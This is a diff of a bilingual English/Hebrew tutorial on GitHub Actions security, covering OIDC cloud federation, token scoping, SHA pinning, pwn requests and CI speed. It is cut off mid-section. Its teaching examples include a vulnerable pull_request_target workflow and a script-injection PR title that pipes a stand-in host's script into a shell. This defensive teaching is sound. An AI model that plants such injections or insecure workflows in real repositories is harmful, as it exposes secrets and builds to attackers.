@@ -15,43 +15,53 @@ window.INFRA.lessons.push({
     en: "A workflow is code that runs with your cloud credentials: federate with OIDC instead of storing keys, give GITHUB_TOKEN the minimum permissions, pin third-party actions by commit SHA, never run fork code with secrets, and make runners ephemeral.",
     he: "Workflow הוא קוד שרץ עם ה-credentials שלך לענן: עובדים עם OIDC במקום לשמור מפתחות, נותנים ל-GITHUB_TOKEN את ההרשאות המינימליות, נועלים actions חיצוניים לפי commit SHA, אף פעם לא מריצים קוד מ-fork עם secrets, ו-runner-ים הם ephemeral."
   },
+  intro: {
+    en: `<p>You're asked to add a deploy job to a repo. The quickest way takes ten minutes: create an AWS key, paste it into the repo's secrets, copy an action from a blog post, and push. It works on the first run, and nobody looks at that file again.</p>
+<p>A few months later the action's author is hacked, and the key is in someone else's hands. This lesson builds the same deploy so that there is no key to steal. By the end you'll be able to read a workflow file, say what each job is allowed to touch, and make it safe, fast and shared between many repos.</p>`,
+    he: `<p>ביקשו ממך להוסיף job של deploy ל-repo. הדרך המהירה לוקחת עשר דקות: יוצרים מפתח ב-AWS, מדביקים אותו ב-secrets של ה-repo, מעתיקים action מאיזה בלוג, ועושים push. זה עובד בריצה הראשונה, ואף אחד לא מסתכל שוב על הקובץ.</p>
+<p>כמה חודשים אחר כך פורצים לכותב של ה-action, והמפתח נמצא אצל מישהו אחר. בשיעור הזה נבנה את אותו deploy כך שלא יהיה מפתח לגנוב. בסוף תדע לקרוא קובץ workflow, להגיד במה כל job רשאי לגעת, ולעשות אותו בטוח, מהיר ומשותף להרבה repos.</p>`
+  },
   analogy: {
     en: "Your CI system is a robot with the master key to the building. Every action you pull in with <code>uses:</code> is a stranger you let ride along with the robot. Pinning by tag is trusting a name badge (anyone who steals the badge printer can reprint it); pinning by SHA is checking a fingerprint. OIDC means the robot gets a visitor pass that expires in an hour instead of carrying a copy of the master key forever.",
     he: "מערכת ה-CI שלך היא רובוט עם המפתח הראשי לבניין. כל action שאתה עושה לו <code>uses:</code> הוא זר שאתה נותן לו לנסוע עם הרובוט. נעילה לפי tag זה לסמוך על תג שם (מי שגונב את מכונת התגים מדפיס חדש); נעילה לפי SHA זה לבדוק טביעת אצבע. OIDC אומר שהרובוט מקבל אישור כניסה שפג אחרי שעה, במקום להסתובב לנצח עם עותק של המפתח הראשי."
   },
   sections: [
     {
-      h: { en: "Anatomy and the trust model", he: "האנטומיה של workflow ומודל האמון" },
+      h: { en: "What runs, and what it's allowed to touch", he: "מה רץ, ובמה מותר לו לגעת" },
       body: {
-        en: `<p>A <strong>workflow</strong> (<code>.github/workflows/*.yml</code>) is triggered by an <strong>event</strong> (<code>push</code>, <code>pull_request</code>, <code>workflow_dispatch</code>, <code>schedule</code>, <code>release</code>…). It contains <strong>jobs</strong> that run in parallel on separate <strong>runners</strong> (fresh VMs on GitHub-hosted) unless chained with <code>needs:</code>. Each job is a list of <strong>steps</strong>: either <code>run:</code> (shell) or <code>uses:</code> (an action — someone else's code, executed with your job's privileges).</p>
-<p>What a job can touch is decided by the event:</p>
+        en: `<p>First, the parts. A <strong>workflow</strong> is a YAML file in <code>.github/workflows/*.yml</code>, and an <strong>event</strong> starts it: <code>push</code>, <code>pull_request</code>, <code>workflow_dispatch</code> (a manual run), <code>schedule</code>, <code>release</code> and others. It contains <strong>jobs</strong>, which run in parallel on separate machines called <strong>runners</strong>, unless you chain them with <code>needs:</code>. On GitHub-hosted runners each job gets a fresh VM.</p>
+<p>A job is a list of <strong>steps</strong>. A step is either <code>run:</code>, a shell command, or <code>uses:</code>, an action. An action is someone else's code, and it runs with all the privileges of your job. So the important question is what those privileges are, and the event decides. In this table, look for the row where strangers' pull requests and secrets come together:</p>
 <table>
 <tr><th>Trigger</th><th>Code that runs</th><th>Secrets?</th><th>GITHUB_TOKEN</th></tr>
 <tr><td><code>push</code> to main</td><td>your merged code</td><td>yes</td><td>as configured</td></tr>
 <tr><td><code>pull_request</code> from a branch in the repo</td><td>PR code</td><td>yes</td><td>as configured</td></tr>
 <tr><td><code>pull_request</code> from a <strong>fork</strong></td><td>PR code (untrusted)</td><td><strong>no</strong></td><td>read-only</td></tr>
-<tr><td><code>pull_request_target</code></td><td>workflow from the <strong>base</strong> branch</td><td><strong>yes</strong></td><td>can write</td></tr>
+<tr><td><code>pull_request_target</code></td><td>workflow from the <strong>default</strong> branch</td><td><strong>yes</strong></td><td>can write</td></tr>
 </table>
-<p>Two settings worth knowing on day one: every job has a default <code>timeout-minutes</code> of <strong>360</strong> (a hung test burns 6 hours of minutes — set 15-30), and organizations created after February 2023 default <code>GITHUB_TOKEN</code> to read-only, while older orgs often still have the permissive read/write default.</p>
-<blockquote>💡 Real world: treat <code>.github/workflows/</code> as production code. Put it under CODEOWNERS owned by the platform/security team — a one-line change there can ship your cloud credentials anywhere.</blockquote>`,
-        he: `<p><strong>Workflow</strong> (<code>.github/workflows/*.yml</code>) מופעל ע"י <strong>event</strong> (<code>push</code>, <code>pull_request</code>, <code>workflow_dispatch</code>, <code>schedule</code>, <code>release</code>…). הוא מכיל <strong>jobs</strong> שרצים במקביל, כל אחד על <strong>runner</strong> נפרד (VM טרי ב-GitHub-hosted), אלא אם שרשרת אותם עם <code>needs:</code>. כל job הוא רשימת <strong>steps</strong>: או <code>run:</code> (shell) או <code>uses:</code> (action — קוד של מישהו אחר שרץ עם ההרשאות של ה-job שלך).</p>
-<p>מה ש-job יכול לגעת בו נקבע לפי ה-event:</p>
+<p>A pull request from a fork is code from someone you don't know, so GitHub gives it no secrets. The last row is the exception: it starts from the same stranger's PR, but has secrets and a write token. We'll come back to it, because that's where people get hurt.</p>
+<p>Two defaults are worth knowing on the first day. The <code>timeout-minutes</code> of a job is <strong>360</strong>, so a hung test burns 6 hours of minutes; set 15-30. And organizations created after February 2023 get a read-only <code>GITHUB_TOKEN</code> by default, while older ones often still have the permissive read/write default.</p>
+<blockquote>💡 Real world: treat <code>.github/workflows/</code> as production code. Put it under CODEOWNERS of the platform or security team, because a one-line change there can send your cloud credentials anywhere.</blockquote>
+<p>Those cloud credentials are the most valuable thing a job holds. Can it deploy without holding any?</p>`,
+        he: `<p>קודם, החלקים. <strong>Workflow</strong> הוא קובץ YAML בתיקייה <code>.github/workflows/*.yml</code>, ומפעיל אותו <strong>event</strong>: <code>push</code>, <code>pull_request</code>, <code>workflow_dispatch</code> (הפעלה ידנית), <code>schedule</code>, <code>release</code> ואחרים. הוא מכיל <strong>jobs</strong>, שרצים במקביל על מכונות נפרדות שנקראות <strong>runners</strong>, אלא אם שרשרת אותם עם <code>needs:</code>. ב-runners של GitHub כל job מקבל VM טרי.</p>
+<p>job הוא רשימה של <strong>steps</strong>. כל step הוא או <code>run:</code>, פקודת shell, או <code>uses:</code>, שמפעיל action. ה-action הוא קוד של מישהו אחר, והוא רץ עם כל ההרשאות של ה-job שלך. לכן השאלה החשובה היא מה ההרשאות האלה, וה-event הוא שקובע. בטבלה, חפש את השורה שבה PR של אדם זר ו-secrets נפגשים:</p>
 <table>
 <tr><th>Trigger</th><th>איזה קוד רץ</th><th>Secrets?</th><th>GITHUB_TOKEN</th></tr>
 <tr><td><code>push</code> ל-main</td><td>הקוד שעבר merge</td><td>כן</td><td>לפי ההגדרה</td></tr>
 <tr><td><code>pull_request</code> מ-branch בתוך ה-repo</td><td>קוד ה-PR</td><td>כן</td><td>לפי ההגדרה</td></tr>
 <tr><td><code>pull_request</code> מ-<strong>fork</strong></td><td>קוד ה-PR (לא אמין)</td><td><strong>לא</strong></td><td>read-only</td></tr>
-<tr><td><code>pull_request_target</code></td><td>ה-workflow מה-branch של ה-<strong>base</strong></td><td><strong>כן</strong></td><td>יכול לכתוב</td></tr>
+<tr><td><code>pull_request_target</code></td><td>ה-workflow מ-<strong>branch ברירת המחדל</strong> של ה-repo</td><td><strong>כן</strong></td><td>יכול לכתוב</td></tr>
 </table>
-<p>שתי הגדרות שכדאי להכיר מהיום הראשון: לכל job יש <code>timeout-minutes</code> ברירת מחדל של <strong>360</strong> (טסט תקוע שורף 6 שעות של דקות — תגדיר 15-30), וארגונים שנוצרו אחרי פברואר 2023 מקבלים <code>GITHUB_TOKEN</code> שהוא read-only כברירת מחדל, בזמן שארגונים ותיקים לרוב עדיין עם ברירת המחדל המתירנית של read/write.</p>
-<blockquote>💡 Real world: תתייחס ל-<code>.github/workflows/</code> כמו לקוד פרודקשן. תשים אותו תחת CODEOWNERS של צוות ה-platform או ה-security — שינוי של שורה אחת שם יכול לשלוח את ה-credentials שלך לענן לכל מקום.</blockquote>`
+<p>PR מ-fork הוא קוד של מישהו שאתה לא מכיר, ולכן GitHub לא נותן לו secrets. השורה האחרונה היא היוצא מן הכלל: היא מתחילה מאותו PR של אדם זר, אבל יש לה secrets ו-token שיכול לכתוב. נחזור אליה, כי שם אנשים נפגעים.</p>
+<p>שתי ברירות מחדל כדאי להכיר מהיום הראשון. ה-<code>timeout-minutes</code> של job הוא <strong>360</strong>, ולכן טסט תקוע שורף 6 שעות של דקות; הגדר 15 עד 30. וארגונים שנוצרו אחרי פברואר 2023 מקבלים <code>GITHUB_TOKEN</code> שהוא read-only כברירת מחדל, בעוד שלארגונים ותיקים יש לא פעם עדיין את ברירת המחדל המתירנית של read/write.</p>
+<blockquote>💡 מהשטח: התייחס ל-<code>.github/workflows/</code> כמו לקוד פרודקשן. שים אותו תחת CODEOWNERS של צוות ה-platform או ה-security, כי שינוי של שורה אחת שם יכול לשלוח את ה-credentials שלך לענן לכל מקום.</blockquote>
+<p>ה-credentials האלה הם הדבר הכי יקר שיש ל-job. האם הוא יכול לעשות deploy בלי להחזיק אותם?</p>`
       }
     },
     {
-      h: { en: "OIDC to AWS, Azure and GCP — no long-lived keys", he: "OIDC ל-AWS, Azure ו-GCP — בלי מפתחות ארוכי-טווח" },
+      h: { en: "OIDC: deploying without a stored key", he: "OIDC: לעשות deploy בלי מפתח שמור" },
       body: {
-        en: `<p>With <code>permissions: id-token: write</code>, a job can request a JWT from <code>https://token.actions.githubusercontent.com</code>. Its <code>sub</code> claim describes exactly who is asking: <code>repo:acme/api:ref:refs/heads/main</code>, <code>repo:acme/api:environment:production</code> or <code>repo:acme/api:pull_request</code>. The cloud verifies the signature and hands back short-lived credentials (AWS default: 1 hour).</p>
-<p><strong>AWS</strong> — IAM OIDC provider + role trust policy:</p>
+        en: `<p>Yes. Instead of keeping a key, the job proves who it is, and the cloud gives it a temporary one. With <code>permissions: id-token: write</code>, the job asks GitHub (<code>https://token.actions.githubusercontent.com</code>) for a JWT, a signed statement. Its <code>sub</code> claim says exactly who is asking: <code>repo:acme/api:ref:refs/heads/main</code>, <code>repo:acme/api:environment:production</code> or <code>repo:acme/api:pull_request</code>. The cloud verifies the signature and returns short-lived credentials (AWS default: 1 hour).</p>
+<p>In <strong>AWS</strong> you register GitHub as an IAM OIDC provider, and write a trust policy on the role. The part that protects you is <code>Condition</code>:</p>
 <pre>{
   "Version": "2012-10-17",
   "Statement": [{
@@ -66,16 +76,19 @@ window.INFRA.lessons.push({
     }
   }]
 }</pre>
-<pre>- uses: aws-actions/configure-aws-credentials@&lt;sha&gt;  # v4
+<p>Only a job of the repo <code>acme/api</code>, running in the <code>production</code> environment, can take this role. In the workflow you name the role, and there is no secret anywhere:</p>
+<pre>- uses: aws-actions/configure-aws-credentials@&lt;sha&gt;  # v6
   with:
     role-to-assume: arn:aws:iam::123456789012:role/gha-api-deploy
     aws-region: eu-central-1
     role-duration-seconds: 900</pre>
-<p><strong>Azure</strong> — a federated credential on an app registration or user-assigned managed identity (issuer <code>https://token.actions.githubusercontent.com</code>, subject <code>repo:acme/api:environment:production</code>, audience <code>api://AzureADTokenExchange</code>), then <code>azure/login</code> with only <code>client-id</code>, <code>tenant-id</code>, <code>subscription-id</code> — no client secret.</p>
-<p><strong>GCP</strong> — a Workload Identity Pool + OIDC provider with an <strong>attribute condition</strong> such as <code>assertion.repository == 'acme/api'</code>, then <code>google-github-actions/auth</code> with <code>workload_identity_provider: projects/123456/locations/global/workloadIdentityPools/github/providers/github</code>.</p>
-<blockquote>⚠️ Production tip: the security of OIDC is 100% in the condition. <code>StringLike "repo:acme/*"</code> means any repo in the org — including a brand-new one an attacker with repo-create rights makes — can assume your prod role. Pin the exact repo plus <code>environment:production</code>, and give PR builds a separate read-only role.</blockquote>`,
-        he: `<p>עם <code>permissions: id-token: write</code>, job יכול לבקש JWT מ-<code>https://token.actions.githubusercontent.com</code>. ה-claim שנקרא <code>sub</code> מתאר בדיוק מי מבקש: <code>repo:acme/api:ref:refs/heads/main</code>, <code>repo:acme/api:environment:production</code> או <code>repo:acme/api:pull_request</code>. הענן מאמת את החתימה ומחזיר credentials קצרי-מועד (ב-AWS ברירת המחדל היא שעה).</p>
-<p><strong>AWS</strong> — OIDC provider ב-IAM ו-trust policy על ה-role:</p>
+<p>One detail changed in 2026. In repositories created after July 15, 2026, or renamed or transferred since then, <code>sub</code> also includes the numeric IDs of the owner and the repo, for example <code>repo:acme@123456/api@456789:environment:production</code>. This stops someone who takes over an old name from passing as you. If the role refuses a job in a new repo, check this first.</p>
+<p>The other clouds use the same idea with other names. In <strong>Azure</strong> it's a federated credential on an app registration or a user-assigned managed identity: issuer <code>https://token.actions.githubusercontent.com</code>, subject <code>repo:acme/api:environment:production</code>, audience <code>api://AzureADTokenExchange</code>. Then <code>azure/login</code> needs only <code>client-id</code>, <code>tenant-id</code> and <code>subscription-id</code>, with no client secret.</p>
+<p>In <strong>GCP</strong> it's a Workload Identity Pool with an OIDC provider and an <strong>attribute condition</strong> such as <code>assertion.repository == 'acme/api'</code>. Then <code>google-github-actions/auth</code> gets <code>workload_identity_provider: projects/123456/locations/global/workloadIdentityPools/github/providers/github</code>.</p>
+<blockquote>⚠️ Production tip: the security of OIDC is all in the condition. <code>StringLike "repo:acme/*"</code> lets any repo in the org take your prod role, including a new one that an attacker with repo-create rights just made. Pin the exact repo plus <code>environment:production</code>, and give PR builds a separate read-only role.</blockquote>
+<p>The key is gone. But the job still has a GitHub token, still runs other people's actions, and there is still that last row in the table.</p>`,
+        he: `<p>כן. במקום לשמור מפתח, ה-job מוכיח מי הוא, והענן נותן לו מפתח זמני. עם <code>permissions: id-token: write</code>, ה-job מבקש מ-GitHub (בכתובת <code>https://token.actions.githubusercontent.com</code>) JWT, הצהרה חתומה. ה-claim שנקרא <code>sub</code> אומר בדיוק מי מבקש: <code>repo:acme/api:ref:refs/heads/main</code>, או <code>repo:acme/api:environment:production</code>, או <code>repo:acme/api:pull_request</code>. הענן מאמת את החתימה ומחזיר credentials קצרי-מועד (ב-AWS ברירת המחדל היא שעה).</p>
+<p>ב-<strong>AWS</strong> רושמים את GitHub כ-OIDC provider ב-IAM, וכותבים trust policy על ה-role. החלק ששומר עליך הוא <code>Condition</code>:</p>
 <pre>{
   "Version": "2012-10-17",
   "Statement": [{
@@ -90,20 +103,23 @@ window.INFRA.lessons.push({
     }
   }]
 }</pre>
-<pre>- uses: aws-actions/configure-aws-credentials@&lt;sha&gt;  # v4
+<p>רק job של ה-repo <code>acme/api</code>, שרץ בסביבת <code>production</code>, יכול לקבל את ה-role הזה. ב-workflow כותבים את שם ה-role, ואין secret בשום מקום:</p>
+<pre>- uses: aws-actions/configure-aws-credentials@&lt;sha&gt;  # v6
   with:
     role-to-assume: arn:aws:iam::123456789012:role/gha-api-deploy
     aws-region: eu-central-1
     role-duration-seconds: 900</pre>
-<p><strong>Azure</strong> — federated credential על app registration או user-assigned managed identity (issuer <code>https://token.actions.githubusercontent.com</code>, subject <code>repo:acme/api:environment:production</code>, audience <code>api://AzureADTokenExchange</code>), ואז <code>azure/login</code> עם <code>client-id</code>, <code>tenant-id</code> ו-<code>subscription-id</code> בלבד — בלי client secret.</p>
-<p><strong>GCP</strong> — Workload Identity Pool ו-OIDC provider עם <strong>attribute condition</strong> כמו <code>assertion.repository == 'acme/api'</code>, ואז <code>google-github-actions/auth</code> עם <code>workload_identity_provider: projects/123456/locations/global/workloadIdentityPools/github/providers/github</code>.</p>
-<blockquote>⚠️ Production tip: כל האבטחה של OIDC נמצאת ב-condition. <code>StringLike "repo:acme/*"</code> אומר שכל repo בארגון — כולל repo חדש שתוקף עם הרשאת יצירת repos פותח — יכול לקבל את ה-role של פרוד. תנעל את ה-repo המדויק ועוד <code>environment:production</code>, ותן ל-builds של PR role נפרד שהוא read-only.</blockquote>`
+<p>פרט אחד השתנה ב-2026. ב-repos שנוצרו אחרי 15 ביולי 2026, או ששינו שם או בעלים מאז, <code>sub</code> כולל גם את המזהים המספריים של הבעלים ושל ה-repo, למשל <code>repo:acme@123456/api@456789:environment:production</code>. כך מי שמשתלט על שם ישן לא יכול להתחזות אליך. אם ה-role דוחה job ב-repo חדש, בדוק קודם את זה.</p>
+<p>בעננים האחרים זה אותו רעיון בשמות אחרים. ב-<strong>Azure</strong> זה federated credential על app registration או על user-assigned managed identity: ה-issuer הוא <code>https://token.actions.githubusercontent.com</code>, ה-subject הוא <code>repo:acme/api:environment:production</code>, וה-audience הוא <code>api://AzureADTokenExchange</code>. אחר כך <code>azure/login</code> צריך רק <code>client-id</code>, <code>tenant-id</code> ו-<code>subscription-id</code>, בלי client secret.</p>
+<p>ב-<strong>GCP</strong> זה Workload Identity Pool עם OIDC provider ועם <strong>attribute condition</strong> כמו <code>assertion.repository == 'acme/api'</code>. אחר כך <code>google-github-actions/auth</code> מקבל <code>workload_identity_provider: projects/123456/locations/global/workloadIdentityPools/github/providers/github</code>.</p>
+<blockquote>⚠️ טיפ לפרודקשן: כל האבטחה של OIDC נמצאת ב-condition. <code>StringLike "repo:acme/*"</code> נותן לכל repo בארגון לקבל את ה-role של פרוד, כולל repo חדש שפתח עכשיו תוקף עם הרשאה ליצור repos. נעל את ה-repo המדויק ועוד <code>environment:production</code>, ותן ל-builds של PR role נפרד שהוא read-only.</blockquote>
+<p>המפתח נעלם. אבל ל-job עדיין יש token של GitHub, הוא עדיין מריץ actions של אחרים, ונשארה גם השורה האחרונה בטבלה.</p>`
       }
     },
     {
-      h: { en: "Least privilege: GITHUB_TOKEN, SHA pinning, pull_request_target", he: "Least privilege: GITHUB_TOKEN, נעילה לפי SHA ו-pull_request_target" },
+      h: { en: "Three doors to close: the token, the actions, the fork", he: "שלוש דלתות לסגור: ה-token, ה-actions וה-fork" },
       body: {
-        en: `<p><strong>1. Scope the token.</strong> Set the workflow default to nothing and grant per job:</p>
+        en: `<p><strong>1. Scope the token.</strong> Set the workflow's default to nothing, and give each job only what it needs. Notice how little the test job gets:</p>
 <pre>permissions: {}            # workflow level: no scopes at all
 jobs:
   test:
@@ -114,10 +130,11 @@ jobs:
       contents: write        # create tag + GitHub release
       id-token: write        # OIDC to the cloud
       packages: write        # push to ghcr.io</pre>
-<p><strong>2. Pin actions by full commit SHA.</strong> Tags are mutable. In March 2025 attackers retargeted every tag of <code>tj-actions/changed-files</code> (used by ~23,000 repos, CVE-2025-30066) to a commit that dumped runner memory — including secrets — into build logs. Repos pinned to a SHA were unaffected.</p>
+<p>If a test dependency turns out to be malicious, it can read the code and nothing else. Only the release job can write.</p>
+<p><strong>2. Pin actions by full commit SHA.</strong> A tag such as <code>v4</code> is only a pointer, and its owner can move it. In March 2025 attackers moved every tag of <code>tj-actions/changed-files</code> (used by ~23,000 repos, CVE-2025-30066) to a commit that dumped the runner's memory, secrets included, into the build logs. Repos that were pinned to a SHA weren't affected. Pinning looks like this:</p>
 <pre>- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2</pre>
-<p>Let Dependabot (<code>package-ecosystem: github-actions</code>) or Renovate bump the SHAs, and enforce it with the org setting "require actions to be pinned to a full-length commit SHA" plus an allow-list of actions.</p>
-<p><strong>3. Never run untrusted code in a privileged context.</strong> <code>pull_request_target</code> exists so a workflow can label or comment on fork PRs — it runs with secrets and a write token. The classic "pwn request" is checking out the PR head and building it:</p>
+<p>The comment is for people, the SHA is what runs. Let Dependabot (<code>package-ecosystem: github-actions</code>) or Renovate update the SHAs in PRs. Enforce it with the org setting "require actions to be pinned to a full-length commit SHA", plus an allow-list of actions.</p>
+<p><strong>3. Never run untrusted code in a privileged context.</strong> This is the last row of the table. <code>pull_request_target</code> exists so that a workflow can label or comment on PRs from forks, so it has secrets and a write token. The classic "pwn request" uses it to check out the PR's own code and build it. Find the two lines that become dangerous together:</p>
 <pre>on: pull_request_target
 jobs:
   build:
@@ -126,9 +143,11 @@ jobs:
         with:
           ref: \${{ github.event.pull_request.head.sha }}   # attacker's code...
       - run: npm install &amp;&amp; npm test                      # ...runs with your secrets</pre>
-<p>A <code>preinstall</code> script in the attacker's <code>package.json</code> now owns your secrets. The same goes for <strong>script injection</strong>: <code>run: echo "\${{ github.event.pull_request.title }}"</code> pastes attacker text straight into bash — a title like <code>"; curl evil.sh | sh; #</code> executes. Pass it through <code>env:</code> instead (<code>env: TITLE: \${{ github.event.pull_request.title }}</code> then <code>"$TITLE"</code>).</p>
-<blockquote>⚠️ Production tip: run <code>zizmor</code> or <code>actionlint</code> in CI against your workflows. They flag unpinned actions, <code>pull_request_target</code> with checkout of the head, template injection and over-broad permissions in seconds.</blockquote>`,
-        he: `<p><strong>1. להגביל את ה-token.</strong> מגדירים ברירת מחדל ריקה ברמת ה-workflow ונותנים הרשאות לכל job בנפרד:</p>
+<p>A <code>preinstall</code> script in the attacker's <code>package.json</code> now owns your secrets. Since v7, <code>actions/checkout</code> refuses this checkout by default, but an older pinned version or a plain <code>git fetch</code> doesn't.</p>
+<p>The same mistake has a smaller form, <strong>script injection</strong>. <code>run: echo "\${{ github.event.pull_request.title }}"</code> pastes the attacker's text straight into bash, and a title like <code>"; curl evil.sh | sh; #</code> is executed. Pass it through a variable instead: <code>env: TITLE: \${{ github.event.pull_request.title }}</code>, and then <code>"$TITLE"</code>.</p>
+<blockquote>⚠️ Production tip: scan your workflows in CI. <code>zizmor</code> flags unpinned actions, dangerous uses of <code>pull_request_target</code>, template injection and over-broad permissions within seconds. <code>actionlint</code> adds syntax checks and also catches script injection.</blockquote>
+<p>Now it's safe. The next complaint will be that it's slow.</p>`,
+        he: `<p><strong>1. להגביל את ה-token.</strong> מגדירים ל-workflow ברירת מחדל ריקה, ונותנים לכל job רק את מה שהוא צריך. שים לב כמה מעט מקבל ה-job של הטסטים:</p>
 <pre>permissions: {}            # workflow level: no scopes at all
 jobs:
   test:
@@ -139,10 +158,11 @@ jobs:
       contents: write        # create tag + GitHub release
       id-token: write        # OIDC to the cloud
       packages: write        # push to ghcr.io</pre>
-<p><strong>2. לנעול actions לפי commit SHA מלא.</strong> Tags ניתנים לשינוי. במרץ 2025 תוקפים הזיזו את כל ה-tags של <code>tj-actions/changed-files</code> (בשימוש של ~23,000 repos, CVE-2025-30066) ל-commit ששפך את הזיכרון של ה-runner — כולל secrets — ללוגים של ה-build. Repos שהיו נעולים על SHA לא נפגעו.</p>
+<p>אם מתברר ש-dependency של הטסטים זדוני, הוא יכול לקרוא את הקוד ותו לא. רק ה-job של ה-release יכול לכתוב.</p>
+<p><strong>2. לנעול actions לפי commit SHA מלא.</strong> tag כמו <code>v4</code> הוא רק מצביע, והבעלים שלו יכול להזיז אותו. במרץ 2025 תוקפים הזיזו את כל ה-tags של <code>tj-actions/changed-files</code> (בשימוש של ~23,000 repos, חולשה CVE-2025-30066) ל-commit ששפך את הזיכרון של ה-runner, כולל secrets, ללוגים של ה-build. repos שהיו נעולים על SHA לא נפגעו. ככה נראית נעילה:</p>
 <pre>- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2</pre>
-<p>תן ל-Dependabot (<code>package-ecosystem: github-actions</code>) או ל-Renovate לעדכן את ה-SHA-ים, ותאכוף את זה עם הגדרת הארגון שמחייבת pinning ל-SHA מלא, יחד עם allow-list של actions.</p>
-<p><strong>3. אף פעם לא להריץ קוד לא אמין בהקשר מורשה.</strong> <code>pull_request_target</code> קיים כדי ש-workflow יוכל לשים label או להגיב על PR-ים מ-fork — הוא רץ עם secrets ו-token עם הרשאות כתיבה. ה-"pwn request" הקלאסי הוא לעשות checkout ל-head של ה-PR ולבנות אותו:</p>
+<p>ההערה היא לבני אדם, וה-SHA הוא מה שרץ. תן ל-Dependabot (עם <code>package-ecosystem: github-actions</code>) או ל-Renovate לעדכן את ה-SHA-ים דרך PR-ים. אכוף את זה עם הגדרת הארגון שמחייבת נעילה ל-SHA מלא, יחד עם allow-list של actions.</p>
+<p><strong>3. אף פעם לא להריץ קוד לא אמין בהקשר עם הרשאות.</strong> זאת השורה האחרונה בטבלה. <code>pull_request_target</code> קיים כדי ש-workflow יוכל לשים label או להגיב על PR מ-fork, ולכן יש לו secrets ו-token שיכול לכתוב. ה-"pwn request" הקלאסי משתמש בו כדי לעשות checkout לקוד של ה-PR עצמו ולבנות אותו. מצא את שתי השורות שנעשות מסוכנות ביחד:</p>
 <pre>on: pull_request_target
 jobs:
   build:
@@ -151,14 +171,17 @@ jobs:
         with:
           ref: \${{ github.event.pull_request.head.sha }}   # attacker's code...
       - run: npm install &amp;&amp; npm test                      # ...runs with your secrets</pre>
-<p>סקריפט <code>preinstall</code> ב-<code>package.json</code> של התוקף שולט עכשיו ב-secrets שלך. אותו דבר עם <strong>script injection</strong>: <code>run: echo "\${{ github.event.pull_request.title }}"</code> מדביק טקסט של התוקף ישר ל-bash — כותרת כמו <code>"; curl evil.sh | sh; #</code> פשוט רצה. מעבירים את זה דרך <code>env:</code> (<code>env: TITLE: \${{ github.event.pull_request.title }}</code> ואז <code>"$TITLE"</code>).</p>
-<blockquote>⚠️ Production tip: תריץ <code>zizmor</code> או <code>actionlint</code> ב-CI על ה-workflows עצמם. הם מסמנים תוך שניות actions לא נעולים, <code>pull_request_target</code> עם checkout של ה-head, template injection והרשאות רחבות מדי.</blockquote>`
+<p>סקריפט <code>preinstall</code> ב-<code>package.json</code> של התוקף שולט עכשיו ב-secrets שלך. מגרסה v7, הפעולה <code>actions/checkout</code> מסרבת ל-checkout כזה כברירת מחדל, אבל גרסה ישנה שנעולה אצלך או <code>git fetch</code> רגיל לא יסרבו.</p>
+<p>לאותה טעות יש צורה קטנה יותר, <strong>script injection</strong>. השורה <code>run: echo "\${{ github.event.pull_request.title }}"</code> מדביקה את הטקסט של התוקף ישר ל-bash, וכותרת כמו <code>"; curl evil.sh | sh; #</code> פשוט רצה. במקום זה מעבירים דרך משתנה: <code>env: TITLE: \${{ github.event.pull_request.title }}</code>, ואז <code>"$TITLE"</code>.</p>
+<blockquote>⚠️ טיפ לפרודקשן: סרוק את ה-workflows עצמם ב-CI. הכלי <code>zizmor</code> מסמן תוך שניות actions לא נעולים, שימוש מסוכן ב-<code>pull_request_target</code>, הזרקת templates והרשאות רחבות מדי. הכלי <code>actionlint</code> מוסיף בדיקות תחביר, וגם תופס script injection.</blockquote>
+<p>עכשיו זה בטוח. התלונה הבאה תהיה שזה איטי.</p>`
       }
     },
     {
       h: { en: "Speed: caching, matrix, concurrency", he: "מהירות: caching, matrix ו-concurrency" },
       body: {
-        en: `<pre>name: ci
+        en: `<p>Most of a slow pipeline is repeated work, or work that waits in line for no reason. This CI workflow deals with both. Look for four things: <code>concurrency</code>, <code>timeout-minutes</code>, <code>matrix</code> and <code>cache</code>:</p>
+<pre>name: ci
 on: [pull_request]
 concurrency:
   group: ci-\${{ github.workflow }}-\${{ github.event.pull_request.number }}
@@ -170,7 +193,7 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        node: [20, 22]
+        node: [22, 24]
         shard: [1, 2, 3, 4]
     steps:
       - uses: actions/checkout@&lt;sha&gt;
@@ -178,13 +201,13 @@ jobs:
         with: { node-version: "\${{ matrix.node }}", cache: npm }
       - run: npm ci
       - run: npx jest --shard=\${{ matrix.shard }}/4</pre>
-<ul>
-<li><strong>Cache</strong>: key on the lockfile hash (<code>hashFiles('**/package-lock.json')</code>). Repos get 10 GB of cache by default; entries unused for 7 days are evicted. PR runs can read caches from the base branch but write only to their own ref scope — that is what keeps a malicious PR from poisoning main's cache.</li>
-<li><strong>Matrix</strong>: up to 256 jobs per matrix. Shard slow test suites (8 shards of a 24-minute suite ≈ 4 minutes wall clock, same billed minutes plus setup overhead).</li>
-<li><strong>Concurrency</strong>: for PRs, <code>cancel-in-progress: true</code>. For deploys, use a group like <code>deploy-production</code> with <code>cancel-in-progress: false</code> — runs queue one at a time, and a newer pending run replaces an older pending one, so you never have two deploys racing on the same environment.</li>
-<li><strong>Path filters</strong>: <code>on: pull_request: paths: ['services/api/**']</code> in a monorepo stops every PR from running every pipeline. Pair it with a required "summary" job so branch protection still works when a workflow is skipped.</li>
-</ul>`,
-        he: `<pre>name: ci
+<p><strong>Cache.</strong> <code>cache: npm</code> saves the downloaded packages, with a key made from the hash of the lockfile. When you write a key yourself, it's <code>hashFiles('**/package-lock.json')</code>. A repo gets 10 GB of cache by default, and entries that nobody used for 7 days are deleted. A PR can read the cache of its base branch, but writes only to its own scope, so a malicious PR can't poison the cache of main.</p>
+<p><strong>Matrix.</strong> The same job runs once for each combination, here 2 versions × 4 shards = 8 jobs, and the limit is 256. Splitting a 24-minute suite into 8 shards takes about 4 minutes on the clock. You pay for the same minutes, plus the setup of each shard.</p>
+<p><strong>Concurrency.</strong> On a PR, a new push makes the previous run useless, so <code>cancel-in-progress: true</code> stops it. A deploy is the opposite case, because you don't want to cut it in the middle. Use a group like <code>deploy-production</code> with <code>cancel-in-progress: false</code>: one deploy runs, one waits, and a newer one replaces the one that waits. Two deploys never race on the same environment. If each of them must run, <code>queue: max</code> keeps up to 100 in line.</p>
